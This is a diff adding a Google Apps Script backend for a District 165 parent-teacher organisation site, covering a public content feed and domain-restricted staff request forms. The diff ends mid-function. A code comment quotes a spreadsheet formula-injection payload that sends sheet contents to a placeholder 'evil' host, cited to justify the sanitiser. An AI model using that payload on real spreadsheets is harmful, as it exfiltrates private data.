@@ -1,0 +1,870 @@
+/**
+ * CEPTA website service
+ * Marengo Union Elementary CSD #165
+ *
+ * Does two jobs from one script, through two separate deployments:
+ *
+ *   A. PUBLIC FEED        Who has access: Anyone
+ *      Returns the page content as JSON. The GitHub Pages site fetches it.
+ *
+ *   B. STAFF REQUEST FORM Who has access: Anyone within <your Workspace>
+ *      Serves the purchase-request form. Google forces a district sign-in,
+ *      so the submitter's address is verified rather than typed.
+ *
+ * Both deployments run this same code. Access is NOT enforced by which URL
+ * someone happens to open — submitRequest() re-checks the signed-in address
+ * on every submission and refuses anything outside ALLOWED_DOMAIN. Deployment
+ * A therefore cannot be used to file a request even if someone finds it.
+ *
+ * SETUP
+ *   1. Open the CEPTA content Sheet > Extensions > Apps Script.
+ *   2. Paste this file in as Code.gs.
+ *   3. Add a second file: File > New > HTML, name it exactly `TicketForm`,
+ *      and paste in apps-script/TicketForm.html.
+ *   4. Run setupSheet() once and approve the permissions prompt.
+ *   5. Create the two deployments described above. Put deployment A's /exec
+ *      URL in ENDPOINT and deployment B's in REQUEST_URL in index.html.
+ *
+ * See README.md for the full runbook.
+ */
+
+/* ------------------------------------------------------------------ */
+/* Configuration                                                       */
+/* ------------------------------------------------------------------ */
+
+/** Only addresses in this domain may file a request. */
+var ALLOWED_DOMAIN = 'marengo165.org';
+
+/** Fallback if the Settings tab has no requestEmail row. */
+var DEFAULT_REQUEST_EMAIL = 'cepta165@gmail.com';
+
+var TABS = {
+  SETTINGS:    'Settings',
+  SCHOOLS:     'Schools',
+  FACTS:       'Quick Facts',
+  OFFICERS:    'Officers',
+  MEETINGS:    'Meetings',
+  EVENTS:      'Events',
+  UPDATES:     'Updates',
+  FUNDING:     'What We Fund',
+  FUNDRAISERS: 'Fundraisers',
+  NEW_HERE:    'New Here Panel',
+  REQUESTS:    'Requests',
+  CLAIMS:      'Classroom Dollar Claims',
+  INCOME:      'Budget Income',
+  SPENDING:    'Budget Spending',
+  ALLOCATION:  'Classroom Dollar Allocation',
+  FUNDED:      'Funded Requests'
+};
+
+/** Dollars per homeroom student for the Classroom Dollars programme. */
+var CLASSROOM_RATE = 6;
+
+var REQUEST_HEADERS = [
+  'Ticket', 'Submitted', 'Status', 'Name', 'District Email', 'Reply To',
+  'School', 'Grade/Dept', 'Item', 'Vendor', 'Link', 'Price Each', 'Qty',
+  'Amount Requested', 'Students Benefiting', 'Justification',
+  'Principal', 'Principal Email', 'Principal Approved',
+  'Classroom Dollars Used', 'If Approved', 'Category', 'Needed By',
+  'One-time/Recurring', 'Notes'
+];
+
+var CLAIM_HEADERS = [
+  'Ticket', 'Submitted', 'Status', 'Name', 'District Email', 'School',
+  'Grade/Dept', 'Homeroom Students', 'Allocation', 'Receipts Total',
+  'Reimburse', 'Receipts Only Confirmed', 'First Claim Confirmed', 'Notes',
+  'Date Paid', 'Check Number'
+];
+
+var SEED = {
+  'Settings': {
+    headers: ['Key', 'Value', 'Notes'],
+    rows: [
+      ['name',           'CEPTA',                             'The big headline'],
+      ['eyebrow',        'Parent & Teacher Organization',     'Small label above the headline'],
+      ['tagline',        "We raise money and organize volunteers for every school in District 165 — funding the playgrounds, assemblies, field trips and classroom supplies the district budget doesn't cover.", 'Intro paragraph'],
+      ['email',          'cepta165@gmail.com',                'Public contact address shown on the page'],
+      ['requestEmail',   'cepta165@gmail.com',                'Where staff purchase requests are sent'],
+      ['facebookHandle', 'CePTA165',                          'Text shown for the Facebook link'],
+      ['facebookUrl',    'https://www.facebook.com/CePTA165', 'Where the Facebook link goes'],
+      ['meetingIntro',   'CEPTA meets in the MCMS library on the same Tuesdays as the Board of Education. Meetings run about an hour. Enter through the main doors and sign in at the office.', 'Paragraph under the Meetings heading'],
+      ['requestUrl',     '',                                  'Paste deployment B /exec URL here to link the form from the site'],
+      ['requestEmailClassroom', '',                           'Optional separate inbox for classroom dollar claims; blank uses requestEmail'],
+      ['budgetStatus',   'example',                           'Set to "live" once real figures are entered. Controls the Example Figures notice.'],
+      ['budgetAsOf',     '2026-12-11',                        'Date shown under the budget tables'],
+      ['budgetCarryover','0',                                 'Balance carried in from last school year'],
+      ['budgetIntro',    '',                                  'Optional replacement for the budget intro paragraph']
+    ]
+  },
+  'Schools': {
+    headers: ['Name', 'Level', 'Color Key'],
+    rows: [
+      ['Locust', 'Elementary',    'locust'],
+      ['Grant',  'Intermediate',  'grant'],
+      ['MCMS',   'Middle School', 'mcms']
+    ]
+  },
+  'Quick Facts': {
+    headers: ['Label', 'Value'],
+    rows: [
+      ['When',  '4:30 p.m., fourth Tuesdays'],
+      ['Where', 'MCMS Library'],
+      ['Who',   'Any District 165 family'],
+      ['Cost',  'No membership fee']
+    ]
+  },
+  'Officers': {
+    headers: ['Role', 'Name', 'Featured'],
+    rows: [
+      ['President',      'Tanya Varney',      'yes'],
+      ['Vice President', 'AnnMarie Miller',   ''],
+      ['Vice President', 'Stephanie Swanson', ''],
+      ['Secretary',      'Alex Hickey',       ''],
+      ['Treasurer',      'Amy While',         '']
+    ]
+  },
+  'Meetings': {
+    headers: ['Date', 'Time', 'Note'],
+    rows: [
+      ['2027-01-26', '4:30 p.m.', ''],
+      ['2027-02-23', '4:30 p.m.', ''],
+      ['2027-03-23', '4:30 p.m.', ''],
+      ['2027-04-27', '4:30 p.m.', ''],
+      ['2027-05-25', '4:30 p.m.', '']
+    ]
+  },
+  'Events': {
+    headers: ['Date', 'Title', 'Time', 'Location', 'School', 'Description'],
+    rows: [
+      ['2027-02-13', 'Family Fun Night', '6:00 p.m.', 'MCMS Gym', 'District-wide', 'Games, pizza and a raffle. Everyone welcome.']
+    ]
+  },
+  'Updates': {
+    headers: ['Date', 'Title', 'Body'],
+    rows: [
+      ['2026-12-11', 'New CEPTA page is live', 'Meeting dates, fundraisers and a new request form for staff all live here now.']
+    ]
+  },
+  'What We Fund': {
+    headers: ['Item'],
+    rows: [
+      ['Playground equipment at Locust and Grant'],
+      ['Family fun nights'],
+      ['Activity days'],
+      ['Student agendas'],
+      ['Take-home folders'],
+      ['School assemblies'],
+      ['Field trips'],
+      ['Classroom supplies'],
+      ['Staff appreciation']
+    ]
+  },
+  'Fundraisers': {
+    headers: ['Name', 'Description', 'School'],
+    rows: [
+      ['Cherrydale',      'Fall catalog sale',         ''],
+      ['Butter Braids',   'Frozen pastry sale',        ''],
+      ['McScare Night',   "McDonald's fundraiser",     ''],
+      ['Art to Remember', 'Student artwork keepsakes', ''],
+      ['Boosterthon',     'Pledge-based fun run',      'Locust'],
+      ['Bowl-a-thon',     'Sponsored bowling event',   'Grant'],
+      ['Color Run',       'Sponsored color run',       'MCMS']
+    ]
+  },
+  'Budget Income': {
+    headers: ['Source', 'Amount', 'Date', 'Notes'],
+    rows: [
+      ['Boosterthon',     '4120', '2026-10-15', 'Locust fun run'],
+      ['Color Run',       '2730', '2026-09-26', 'MCMS'],
+      ['Cherrydale',      '2090', '2026-10-30', 'Fall catalog'],
+      ['Butter Braids',   '1480', '2026-11-14', ''],
+      ['Bowl-a-thon',     '1110', '2026-11-07', 'Grant'],
+      ['Art to Remember', '595',  '2026-12-01', ''],
+      ['McScare Night',   '355',  '2026-10-29', '']
+    ]
+  },
+  'Budget Spending': {
+    headers: ['Category', 'Amount', 'School', 'Date', 'Notes'],
+    rows: [
+      ['Playground',         '3400', 'Grant',         '2026-09-18', 'Gaga ball pit and surfacing'],
+      ['Classroom dollars',  '2106', 'District-wide', '2026-12-01', 'Reimbursements paid to date'],
+      ['Assemblies',         '1350', 'District-wide', '2026-10-22', 'Author visit'],
+      ['Family events',      '985',  'District-wide', '2026-11-20', 'Family fun night'],
+      ['Field trips',        '740',  'Locust',        '2026-10-09', ''],
+      ['Staff appreciation', '564',  'District-wide', '2026-11-25', '']
+    ]
+  },
+  'Classroom Dollar Allocation': {
+    headers: ['School', 'Homeroom Students', 'Claimed To Date'],
+    rows: [
+      ['Locust', '242', '1044'],
+      ['Grant',  '191', '630'],
+      ['MCMS',   '232', '432']
+    ]
+  },
+  'Funded Requests': {
+    headers: ['Date', 'What', 'School', 'Amount'],
+    rows: [
+      ['2026-11-18', 'Leveled reader sets for second grade', 'Locust',        '480'],
+      ['2026-11-04', 'Gaga ball pit',                        'Grant',         '1250'],
+      ['2026-10-22', 'Author visit and assembly',            'District-wide', '900'],
+      ['2026-10-14', 'Robotics club parts',                  'MCMS',          '615'],
+      ['2026-09-23', 'Indoor recess games',                  'Locust',        '240']
+    ]
+  },
+  'New Here Panel': {
+    headers: ['Paragraph'],
+    rows: [
+      ["You don't need to join anything or bring anything. Sit in, listen, and see what's being planned for your child's building."],
+      ["There's no membership fee and no obligation to volunteer afterward. Most people start by helping at one event."]
+    ]
+  }
+};
+
+/* ------------------------------------------------------------------ */
+/* One-time setup                                                      */
+/* ------------------------------------------------------------------ */
+
+function setupSheet() {
+  var ss = SpreadsheetApp.getActiveSpreadsheet();
+  var created = [];
+
+  Object.keys(SEED).forEach(function (tabName) {
+    if (ss.getSheetByName(tabName)) return;
+    var def = SEED[tabName];
+    var sheet = ss.insertSheet(tabName);
+
+    sheet.getRange(1, 1, 1, def.headers.length)
+      .setValues([def.headers])
+      .setFontWeight('bold')
+      .setBackground('#2d1b5e')
+      .setFontColor('#ffffff');
+
+    if (def.rows.length) {
+      sheet.getRange(2, 1, def.rows.length, def.headers.length)
+        .setNumberFormat('@')
+        .setValues(def.rows);
+    }
+
+    sheet.setFrozenRows(1);
+    for (var c = 1; c <= def.headers.length; c++) sheet.autoResizeColumn(c);
+    created.push(tabName);
+  });
+
+  if (!ss.getSheetByName(TABS.REQUESTS)) {
+    var req = ss.insertSheet(TABS.REQUESTS);
+    req.getRange(1, 1, 1, REQUEST_HEADERS.length)
+      .setValues([REQUEST_HEADERS])
+      .setFontWeight('bold')
+      .setBackground('#2d1b5e')
+      .setFontColor('#ffffff');
+    req.setFrozenRows(1);
+    req.setColumnWidth(1, 130);
+    req.setColumnWidth(7, 240);
+    req.setColumnWidth(12, 320);
+    created.push(TABS.REQUESTS);
+  }
+
+  if (!ss.getSheetByName(TABS.CLAIMS)) {
+    var cl = ss.insertSheet(TABS.CLAIMS);
+    cl.getRange(1, 1, 1, CLAIM_HEADERS.length)
+      .setValues([CLAIM_HEADERS])
+      .setFontWeight('bold').setBackground('#2d1b5e').setFontColor('#ffffff');
+    cl.setFrozenRows(1);
+    cl.setColumnWidth(1, 130);
+    created.push(TABS.CLAIMS);
+  }
+
+  var blank = ss.getSheetByName('Sheet1');
+  if (blank && ss.getSheets().length > 1 && blank.getLastRow() === 0) ss.deleteSheet(blank);
+
+  addNotes_(ss);
+
+  SpreadsheetApp.getUi().alert(
+    created.length
+      ? 'Created: ' + created.join(', ') + '\n\nNext: create the two web app deployments described at the top of Code.gs.'
+      : 'All tabs already exist. Nothing changed.'
+  );
+}
+
+function addNotes_(ss) {
+  var settings = ss.getSheetByName(TABS.SETTINGS);
+  if (settings) {
+    settings.getRange('A1').setNote(
+      'Edit values in column B. Do not rename tabs or header rows — the website reads them by name.\n\n' +
+      'Dates use YYYY-MM-DD. Past meetings and events drop off the website automatically, ' +
+      'so old rows can stay as a record.'
+    );
+  }
+  var req = ss.getSheetByName(TABS.REQUESTS);
+  if (req) {
+    req.getRange('C1').setNote(
+      'Status is yours to manage. Suggested values: New, Reviewing, Approved, ' +
+      'Partially approved, Declined, Purchased. The website never reads this tab.'
+    );
+  }
+}
+
+/* ------------------------------------------------------------------ */
+/* Reading helpers                                                     */
+/* ------------------------------------------------------------------ */
+
+function readRows_(tabName) {
+  var sheet = SpreadsheetApp.getActiveSpreadsheet().getSheetByName(tabName);
+  if (!sheet) return [];
+
+  var values = sheet.getDataRange().getValues();
+  if (values.length < 2) return [];
+
+  var headers = values[0].map(function (h) { return String(h).trim(); });
+
+  return values.slice(1).reduce(function (out, row) {
+    if (row.every(function (cell) { return String(cell).trim() === ''; })) return out;
+    var record = {};
+    headers.forEach(function (h, i) {
+      if (h) record[h] = typeof row[i] === 'string' ? row[i].trim() : row[i];
+    });
+    out.push(record);
+    return out;
+  }, []);
+}
+
+function readSettings_() {
+  var out = {};
+  readRows_(TABS.SETTINGS).forEach(function (r) {
+    var key = String(r.Key || '').trim();
+    if (key) out[key] = String(r.Value == null ? '' : r.Value);
+  });
+  return out;
+}
+
+function toIsoDate_(value) {
+  if (value instanceof Date && !isNaN(value.getTime())) {
+    return Utilities.formatDate(value, Session.getScriptTimeZone(), 'yyyy-MM-dd');
+  }
+  var text = String(value == null ? '' : value).trim();
+  if (/^\d{4}-\d{2}-\d{2}$/.test(text)) return text;
+  var parsed = new Date(text);
+  return isNaN(parsed.getTime())
+    ? ''
+    : Utilities.formatDate(parsed, Session.getScriptTimeZone(), 'yyyy-MM-dd');
+}
+
+function truthy_(value) {
+  return /^(yes|y|true|x|1)$/i.test(String(value == null ? '' : value).trim());
+}
+
+/* ------------------------------------------------------------------ */
+/* Public feed                                                         */
+/* ------------------------------------------------------------------ */
+
+function num_(v) {
+  var n = parseFloat(String(v == null ? '' : v).replace(/[$,\s]/g, ''));
+  return isFinite(n) ? n : 0;
+}
+
+function buildBudget_(settings) {
+  return {
+    status:    (settings.budgetStatus || 'example').toLowerCase(),
+    asOf:      settings.budgetAsOf || '',
+    intro:     settings.budgetIntro || '',
+    carryover: num_(settings.budgetCarryover),
+    income: readRows_(TABS.INCOME)
+      .filter(function (r) { return String(r.Source || '').trim(); })
+      .map(function (r) {
+        return { source: String(r.Source), amount: num_(r.Amount), date: toIsoDate_(r.Date), notes: String(r.Notes || '') };
+      }),
+    spending: readRows_(TABS.SPENDING)
+      .filter(function (r) { return String(r.Category || '').trim(); })
+      .map(function (r) {
+        return {
+          category: String(r.Category), amount: num_(r.Amount),
+          school: String(r.School || ''), date: toIsoDate_(r.Date), notes: String(r.Notes || '')
+        };
+      }),
+    classroomDollars: readRows_(TABS.ALLOCATION)
+      .filter(function (r) { return String(r.School || '').trim(); })
+      .map(function (r) {
+        return {
+          school: String(r.School),
+          students: num_(r['Homeroom Students']),
+          claimed: num_(r['Claimed To Date']),
+          rate: CLASSROOM_RATE
+        };
+      }),
+    funded: readRows_(TABS.FUNDED)
+      .filter(function (r) { return String(r.What || '').trim(); })
+      .map(function (r) {
+        return { date: toIsoDate_(r.Date), what: String(r.What), school: String(r.School || ''), amount: num_(r.Amount) };
+      })
+  };
+}
+
+function buildPayload() {
+  var settings = readSettings_();
+
+  return {
+    updated: Utilities.formatDate(new Date(), Session.getScriptTimeZone(), 'yyyy-MM-dd'),
+    source: 'sheet',
+    requestUrl: settings.requestUrl || '',
+    org: {
+      name:           settings.name || 'CEPTA',
+      eyebrow:        settings.eyebrow || '',
+      tagline:        settings.tagline || '',
+      email:          settings.email || '',
+      facebookHandle: settings.facebookHandle || '',
+      facebookUrl:    settings.facebookUrl || ''
+    },
+    meetingIntro: settings.meetingIntro || '',
+    schools: readRows_(TABS.SCHOOLS).map(function (r) {
+      return { name: String(r.Name || ''), level: String(r.Level || ''), key: String(r['Color Key'] || '') };
+    }),
+    facts: readRows_(TABS.FACTS).map(function (r) {
+      return { label: String(r.Label || ''), value: String(r.Value || '') };
+    }),
+    officers: readRows_(TABS.OFFICERS)
+      .filter(function (r) { return String(r.Name || '').trim(); })
+      .map(function (r) {
+        return { role: String(r.Role || ''), name: String(r.Name || ''), lead: truthy_(r.Featured) };
+      }),
+    meetings: readRows_(TABS.MEETINGS)
+      .map(function (r) {
+        return { date: toIsoDate_(r.Date), time: String(r.Time || ''), note: String(r.Note || '') };
+      })
+      .filter(function (m) { return m.date; }),
+    events: readRows_(TABS.EVENTS)
+      .map(function (r) {
+        return {
+          date:        toIsoDate_(r.Date),
+          title:       String(r.Title || ''),
+          time:        String(r.Time || ''),
+          location:    String(r.Location || ''),
+          school:      String(r.School || ''),
+          description: String(r.Description || '')
+        };
+      })
+      .filter(function (e) { return e.date && e.title; }),
+    updates: readRows_(TABS.UPDATES)
+      .map(function (r) {
+        return { date: toIsoDate_(r.Date), title: String(r.Title || ''), body: String(r.Body || '') };
+      })
+      .filter(function (u) { return u.title; }),
+    newHere: readRows_(TABS.NEW_HERE)
+      .map(function (r) { return String(r.Paragraph || '').trim(); })
+      .filter(Boolean),
+    funding: readRows_(TABS.FUNDING)
+      .map(function (r) { return String(r.Item || '').trim(); })
+      .filter(Boolean),
+    budget: buildBudget_(settings),
+    fundraisers: readRows_(TABS.FUNDRAISERS)
+      .filter(function (r) { return String(r.Name || '').trim(); })
+      .map(function (r) {
+        return {
+          name:   String(r.Name || ''),
+          detail: String(r.Description || ''),
+          school: String(r.School || '').trim()
+        };
+      })
+  };
+}
+
+/* ------------------------------------------------------------------ */
+/* Web app entry point                                                 */
+/* ------------------------------------------------------------------ */
+
+function doGet(e) {
+  var page = (e && e.parameter && e.parameter.page) || '';
+
+  if (page === 'request') {
+    var requested = (e && e.parameter && e.parameter.type) || '';
+    if (requested !== 'classroom' && requested !== 'funding') requested = '';
+
+    var template = HtmlService.createTemplateFromFile('TicketForm');
+    template.initialType = requested;
+
+    return template.evaluate()
+      .setTitle('Request CEPTA Support')
+      .addMetaTag('viewport', 'width=device-width, initial-scale=1')
+      .setXFrameOptionsMode(HtmlService.XFrameOptionsMode.DEFAULT);
+  }
+
+  var body;
+  try {
+    var cache = CacheService.getScriptCache();
+    body = cache.get('payload');
+    if (!body) {
+      body = JSON.stringify(buildPayload());
+      cache.put('payload', body, 300);
+    }
+  } catch (err) {
+    body = JSON.stringify({ error: String(err && err.message ? err.message : err) });
+  }
+
+  return ContentService.createTextOutput(body).setMimeType(ContentService.MimeType.JSON);
+}
+
+/* ------------------------------------------------------------------ */
+/* Identity                                                            */
+/* ------------------------------------------------------------------ */
+
+/**
+ * The verified signed-in address, or '' if Google won't tell us.
+ * Never trust an address sent from the browser.
+ */
+function viewerEmail_() {
+  try {
+    var email = Session.getActiveUser().getEmail();
+    return email ? String(email).trim().toLowerCase() : '';
+  } catch (err) {
+    return '';
+  }
+}
+
+function inAllowedDomain_(email) {
+  return !!email && email.slice(-(ALLOWED_DOMAIN.length + 1)) === '@' + ALLOWED_DOMAIN;
+}
+
+/** Called by the form on load, to set the UI only. */
+function getViewer() {
+  var email = viewerEmail_();
+  if (!email) {
+    return {
+      email: '',
+      allowed: false,
+      message: 'We can\'t see a district account for this browser. Open the form from the CEPTA page ' +
+               'while signed in to your @' + ALLOWED_DOMAIN + ' Google account, or switch accounts and reload.'
+    };
+  }
+  if (!inAllowedDomain_(email)) {
+    return {
+      email: email,
+      allowed: false,
+      message: 'This form is limited to @' + ALLOWED_DOMAIN + ' accounts. You are signed in as ' + email +
+               '. Switch to your district account and reload this page.'
+    };
+  }
+  return { email: email, allowed: true, message: '' };
+}
+
+/* ------------------------------------------------------------------ */
+/* Request submission                                                  */
+/* ------------------------------------------------------------------ */
+
+function nextTicketId_(sheet, kind) {
+  var year = Utilities.formatDate(new Date(), Session.getScriptTimeZone(), 'yyyy');
+  var prefix = 'CEPTA-' + (kind || 'REQ') + '-' + year + '-';
+  var last = sheet.getLastRow();
+  var highest = 0;
+
+  if (last > 1) {
+    sheet.getRange(2, 1, last - 1, 1).getValues().forEach(function (row) {
+      var m = new RegExp('^' + prefix + '(\\d+)$').exec(String(row[0] || '').trim());
+      if (m) highest = Math.max(highest, parseInt(m[1], 10));
+    });
+  }
+  return prefix + ('000' + (highest + 1)).slice(-4);
+}
+
+function clean_(value, max) {
+  return String(value == null ? '' : value).trim().slice(0, max || 500);
+}
+
+/**
+ * Neutralise spreadsheet formula injection.
+ *
+ * Google Sheets evaluates a cell beginning with = + - @ (or a leading tab /
+ * carriage return) as a formula. Submitted text is written by appendRow, so
+ * without this a teacher could file "=IMPORTXML(\"https://evil/?d=\"&A1)" in a
+ * free-text field and have it execute - and exfiltrate the sheet - the moment
+ * a CEPTA officer opens the tab. Prefixing with an apostrophe forces Sheets to
+ * treat the value as text; the apostrophe is not part of the stored string and
+ * is not displayed.
+ */
+function safeCell_(value) {
+  var text = String(value == null ? '' : value);
+  return /^[=+\-@\t\r]/.test(text) ? "'" + text : text;
+}
+
+function isEmail_(value) {
+  return /^[^@\s]+@[^@\s]+\.[^@\s]+$/.test(String(value || '').trim());
+}
+
+/**
+ * Called from TicketForm.html for BOTH request types.
+ *
+ * The submitter's address comes from the Google session, never from the
+ * payload, so a forged form cannot spoof it. The domain is re-checked here on
+ * every submission regardless of which deployment served the page.
+ */
+function submitRequest(payload) {
+  var email = viewerEmail_();
+  if (!inAllowedDomain_(email)) {
+    return {
+      ok: false,
+      message: 'Only @' + ALLOWED_DOMAIN + ' accounts can file a request. Sign in with your district account and try again.'
+    };
+  }
+
+  payload = payload || {};
+  return payload.type === 'classroom'
+    ? submitClassroomClaim_(email, payload)
+    : submitFundingRequest_(email, payload);
+}
+
+/* ---- Form 1: Classroom Dollars ---- */
+
+function submitClassroomClaim_(email, p) {
+  var name     = clean_(p.name, 120);
+  var school   = clean_(p.school, 60);
+  var grade    = clean_(p.grade, 120);
+  var students = parseInt(p.students, 10);
+  var receipts = parseFloat(p.receipts);
+
+  if (!name) return { ok: false, message: 'Please enter your name.' };
+  if (!school) return { ok: false, message: 'Please choose your school.' };
+  if (!grade) return { ok: false, message: 'Please add your grade or department.' };
+  if (!isFinite(students) || students < 1) return { ok: false, message: 'Enter your homeroom student count.' };
+  if (!isFinite(receipts) || receipts < 0) return { ok: false, message: 'Enter your receipt total.' };
+  if (!p.only || !p.once) return { ok: false, message: 'Please confirm both statements before sending.' };
+
+  var allocation = students * CLASSROOM_RATE;
+  var reimburse = Math.min(receipts, allocation);
+  var stamp = Utilities.formatDate(new Date(), Session.getScriptTimeZone(), 'yyyy-MM-dd HH:mm');
+
+  var sheet = SpreadsheetApp.getActiveSpreadsheet().getSheetByName(TABS.CLAIMS);
+  if (!sheet) return { ok: false, message: 'The claims tab is missing. Ask the site administrator to run setupSheet().' };
+
+  var lock = LockService.getScriptLock();
+  try { lock.waitLock(20000); }
+  catch (err) { return { ok: false, message: 'The form is busy. Please try again in a few seconds.' }; }
+
+  var ticketId;
+  try {
+    ticketId = nextTicketId_(sheet, 'CD');
+    sheet.appendRow([
+      ticketId, stamp, 'New',
+      safeCell_(name), safeCell_(email), safeCell_(school), safeCell_(grade),
+      students, allocation, receipts, reimburse,
+      p.only ? 'Yes' : 'No', p.once ? 'Yes' : 'No',
+      safeCell_(clean_(p.notes, 1500)), '', ''
+    ]);
+  } finally { lock.releaseLock(); }
+
+  var settings = readSettings_();
+  var to = settings.requestEmailClassroom || settings.requestEmail || DEFAULT_REQUEST_EMAIL;
+
+  var detail =
+    row_('Name', name) + row_('School', school) + row_('Grade / dept', grade) +
+    row_('Homeroom students', students) +
+    row_('Allocation', money_(allocation) + '  (' + students + ' \u00d7 ' + money_(CLASSROOM_RATE) + ')') +
+    row_('Receipts total', money_(receipts)) +
+    row_('To reimburse', money_(reimburse)) +
+    (receipts > allocation ? row_('Note', 'Receipts exceed allocation by ' + money_(receipts - allocation) + '.') : '');
+
+  try {
+    sendMail_({
+      to: to, cc: email, replyTo: email,
+      subject: '[' + ticketId + '] Classroom Dollars \u2014 ' + name + ' \u2014 ' + money_(reimburse),
+      heading: 'Classroom dollars claim', ticketId: ticketId,
+      who: name + ' \u00b7 ' + email, stamp: stamp, detail: detail,
+      blocks: [
+        { label: 'Confirmed by the teacher', text: 'Receipts cover only the items claimed. This is their only claim this school year.' },
+        clean_(p.notes, 1500) ? { label: 'Notes', text: clean_(p.notes, 1500) } : null
+      ],
+      footer: 'Logged in the "' + TABS.CLAIMS + '" tab. Receipts are handed in separately.'
+    });
+  } catch (err) {
+    console.error('Claim mail failed for ' + ticketId + ': ' + err);
+    return { ok: true, ticketId: ticketId,
+      message: 'Your claim was recorded as ' + ticketId + ', but the email notification did not go out. ' +
+               'Mention the ticket number to a CEPTA officer so they can check.' };
+  }
+
+  return { ok: true, ticketId: ticketId,
+    message: 'CEPTA has your claim and a copy is in your inbox. Hand your receipts to a CEPTA officer or your school office \u2014 the claim is settled once they are in.' };
+}
+
+/* ---- Form 2: Staff Financial Request ---- */
+
+function submitFundingRequest_(email, p) {
+  var name   = clean_(p.name, 120);
+  var school = clean_(p.school, 60);
+  var grade  = clean_(p.grade, 120);
+  var item   = clean_(p.item, 200);
+  var vendor = clean_(p.vendor, 200);
+  var justification = clean_(p.justification, 2000);
+  var principal = clean_(p.principal, 120);
+  var principalEmail = clean_(p.principalEmail, 160).toLowerCase();
+  var price = parseFloat(p.price);
+  var qty = parseInt(p.qty, 10);
+  var students = parseInt(p.students, 10);
+
+  if (!name) return { ok: false, message: 'Please enter your name.' };
+  if (!school) return { ok: false, message: 'Please choose a school.' };
+  if (!grade) return { ok: false, message: 'Please add your grade or department.' };
+  if (!item) return { ok: false, message: 'Please name the item.' };
+  if (!vendor) return { ok: false, message: 'Please name a vendor.' };
+  if (!isFinite(price) || price < 0) return { ok: false, message: 'Please enter a valid price.' };
+  if (!isFinite(qty) || qty < 1) return { ok: false, message: 'Please enter a quantity of at least 1.' };
+  if (!isFinite(students) || students < 1) return { ok: false, message: 'How many students will this benefit?' };
+  if (!justification) return { ok: false, message: 'Please say what the money is for.' };
+  if (!principal) return { ok: false, message: 'Please name the principal who approved this.' };
+  if (!isEmail_(principalEmail) || !inAllowedDomain_(principalEmail)) {
+    return { ok: false,
+      message: 'The principal\'s email must be an @' + ALLOWED_DOMAIN + ' address. ' +
+               'Submissions are copied to that address, so it has to be a district mailbox.' };
+  }
+  if (!p.approved) return { ok: false, message: 'CEPTA can only review requests a principal has already approved.' };
+
+  var url = clean_(p.url, 500);
+  if (url && !/^https?:\/\//i.test(url)) url = '';
+
+  var total = price * qty;
+  /* Reply-to is attacker-controlled text, and it is sent to CEPTA's inbox.
+     Only honour it when it is a real address; otherwise fall back to the
+     address Google verified. A phone number stays in the body, not the header. */
+  var contact = clean_(p.contact, 160);
+  var replyTo = isEmail_(contact) ? contact : email;
+  var stamp = Utilities.formatDate(new Date(), Session.getScriptTimeZone(), 'yyyy-MM-dd HH:mm');
+
+  var sheet = SpreadsheetApp.getActiveSpreadsheet().getSheetByName(TABS.REQUESTS);
+  if (!sheet) return { ok: false, message: 'The Requests tab is missing. Ask the site administrator to run setupSheet().' };
+
+  var lock = LockService.getScriptLock();
+  try { lock.waitLock(20000); }
+  catch (err) { return { ok: false, message: 'The form is busy. Please try again in a few seconds.' }; }
+
+  var ticketId;
+  try {
+    ticketId = nextTicketId_(sheet, 'REQ');
+    sheet.appendRow([
+      ticketId, stamp, 'New',
+      safeCell_(name), safeCell_(email), safeCell_(replyTo),
+      safeCell_(school), safeCell_(grade),
+      safeCell_(item), safeCell_(vendor), safeCell_(url),
+      price, qty, total, students,
+      safeCell_(justification),
+      safeCell_(principal), safeCell_(principalEmail), p.approved ? 'Yes' : 'No',
+      safeCell_(clean_(p.classroomUsed, 80)), safeCell_(clean_(p.fulfil, 80)),
+      safeCell_(clean_(p.category, 60)), toIsoDate_(p.neededBy),
+      safeCell_(clean_(p.recurring, 60)), safeCell_(clean_(p.notes, 2000))
+    ]);
+  } finally { lock.releaseLock(); }
+
+  var settings = readSettings_();
+  var to = settings.requestEmail || DEFAULT_REQUEST_EMAIL;
+
+  var detail =
+    row_('Name', name) + row_('School', school) + row_('Grade / dept', grade) +
+    row_('Item', item) + row_('Vendor', vendor) +
+    (url ? '<tr><td style="padding:7px 14px 7px 0;color:#5d556e;vertical-align:top;">Link</td>' +
+      '<td style="padding:7px 0;"><a href="' + escapeHtml_(url) + '">' + escapeHtml_(url) + '</a></td></tr>' : '') +
+    row_('Price each', money_(price)) + row_('Quantity', qty) +
+    row_('Amount requested', money_(total)) +
+    row_('Students benefiting', students) +
+    row_('Needed by', toIsoDate_(p.neededBy)) +
+    row_('Category', clean_(p.category, 60)) +
+    row_('One-time / recurring', clean_(p.recurring, 60)) +
+    row_('Classroom dollars', clean_(p.classroomUsed, 80)) +
+    row_('If approved', clean_(p.fulfil, 80)) +
+    row_('Principal', principal + ' (' + principalEmail + ')') +
+    (contact && !isEmail_(contact) ? row_('Preferred contact', contact) : '');
+
+  try {
+    sendMail_({
+      to: to, cc: [email, principalEmail].join(','), replyTo: replyTo,
+      subject: '[' + ticketId + '] ' + item + ' \u2014 ' + money_(total) + ' \u2014 ' + school,
+      heading: 'Staff financial request', ticketId: ticketId,
+      who: name + ' \u00b7 ' + email, stamp: stamp, detail: detail,
+      blocks: [
+        { label: 'What the money is for', text: justification },
+        { label: 'Principal approval', text: principal + ' has approved this request. This email copies them, so a reply-all stands as the approval record.' },
+        clean_(p.notes, 2000) ? { label: 'Additional notes', text: clean_(p.notes, 2000) } : null
+      ],
+      footer: 'Logged in the "' + TABS.REQUESTS + '" tab. Reply to this message to reach the requester.'
+    });
+  } catch (err) {
+    console.error('Request mail failed for ' + ticketId + ': ' + err);
+    return { ok: true, ticketId: ticketId,
+      message: 'Your request was recorded as ' + ticketId + ', but the email notification did not go out. ' +
+               'Mention the ticket number to a CEPTA officer so they can check.' };
+  }
+
+  return { ok: true, ticketId: ticketId,
+    message: 'CEPTA has your request, and your principal is copied. It goes to the next monthly meeting for approval \u2014 please hold off on buying anything until you hear back.' };
+}
+
+/* ------------------------------------------------------------------ */
+/* Email                                                               */
+/* ------------------------------------------------------------------ */
+
+function escapeHtml_(v) {
+  return String(v == null ? '' : v)
+    .replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/>/g, '&gt;')
+    .replace(/"/g, '&quot;').replace(/'/g, '&#39;');
+}
+
+function money_(n) {
+  return '$' + Number(n || 0).toFixed(2).replace(/\B(?=(\d{3})+(?!\d))/g, ',');
+}
+
+function row_(label, value) {
+  if (value === '' || value == null) return '';
